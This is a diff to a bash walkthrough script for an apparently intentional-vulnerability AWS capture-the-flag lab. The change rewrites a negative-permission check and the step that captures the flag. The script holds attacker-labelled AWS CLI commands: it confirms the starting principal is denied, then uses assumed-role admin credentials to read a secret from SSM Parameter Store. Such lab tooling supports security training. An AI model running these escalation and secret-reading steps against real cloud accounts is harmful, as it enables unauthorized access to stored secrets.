@@ -125,15 +125,22 @@ if [[ ! $CURRENT_IDENTITY == *"$STARTING_USER"* ]]; then
 fi
 echo -e "${GREEN}✓ Verified identity as $STARTING_USER${NC}\n"
 
-# [EXPLOIT] Step 3: Verify we don't have admin permissions yet
-echo -e "${YELLOW}Step 3: Verifying we don't have admin permissions yet${NC}"
+# [EXPLOIT] Step 3: Confirm starting principal cannot read the SSM flag
+# Negative test: the starting principal must NOT be able to read the CTF flag
+# (it has no ssm:GetParameter). This replaces the old iam list-users check,
+# which broke once situational-awareness recon permissions were granted.
+echo -e "${YELLOW}Step 3: Confirming starting principal cannot read SSM flag (expect AccessDenied)${NC}"
+FLAG_PARAM_NAME="/pathfinding-labs/flags/sts-001-to-admin"
 use_starting_creds
-echo "Attempting to list IAM users (should fail)..."
-show_cmd "Attacker" "aws iam list-users --max-items 1"
-if aws iam list-users --max-items 1 &> /dev/null; then
-    echo -e "${RED}⚠ Unexpectedly have list-users permission already${NC}"
+show_cmd "Attacker" "aws ssm get-parameter --name $FLAG_PARAM_NAME --region $AWS_REGION"
+PROVE_CANT_OUTPUT=$(aws ssm get-parameter --name "$FLAG_PARAM_NAME" --region "$AWS_REGION" 2>&1 || true)
+echo "$PROVE_CANT_OUTPUT"
+if echo "$PROVE_CANT_OUTPUT" | grep -q "AccessDenied\|is not authorized"; then
+    echo -e "${GREEN}✓ Confirmed: Cannot read the CTF flag without escalating (as expected)${NC}"
 else
-    echo -e "${GREEN}✓ Confirmed: Cannot list IAM users (no admin access yet)${NC}"
+    echo -e "${RED}ERROR: Starting principal read the SSM flag without escalating.${NC}"
+    echo -e "${RED}Remove ssm:GetParameter from the starting principal's Terraform IAM policy.${NC}"
+    exit 1
 fi
 echo ""
 
@@ -166,23 +173,12 @@ if [[ ! $NEW_IDENTITY == *"$ADMIN_ROLE_NAME"* ]]; then
 fi
 echo -e "${GREEN}✓ Verified identity as $ADMIN_ROLE_NAME${NC}\n"
 
-# [EXPLOIT] Step 6: Verify admin permissions with assumed role
-echo -e "${YELLOW}Step 6: Verifying admin permissions with assumed role${NC}"
-echo "Attempting to list IAM users..."
-show_cmd "Attacker" "aws iam list-users --max-items 3 --output table"
-if aws iam list-users --max-items 3 --output table; then
-    echo -e "${GREEN}✓ Successfully listed IAM users!${NC}"
-    echo -e "${GREEN}✓ ADMIN ACCESS CONFIRMED${NC}"
-else
-    echo -e "${RED}⚠ Unexpected: Cannot list IAM users${NC}"
-    exit 1
-fi
 echo ""
 
-# [EXPLOIT] Step 7: Capture the CTF flag
+# [EXPLOIT] Step 6: Capture the CTF flag
 # The assumed role has AdministratorAccess, which grants ssm:GetParameter implicitly.
 # Use the current session credentials (assumed role) to read the scenario flag.
-echo -e "${YELLOW}Step 7: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 6: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/sts-001-to-admin"
 show_attack_cmd "Attacker (assumed role)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
 FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
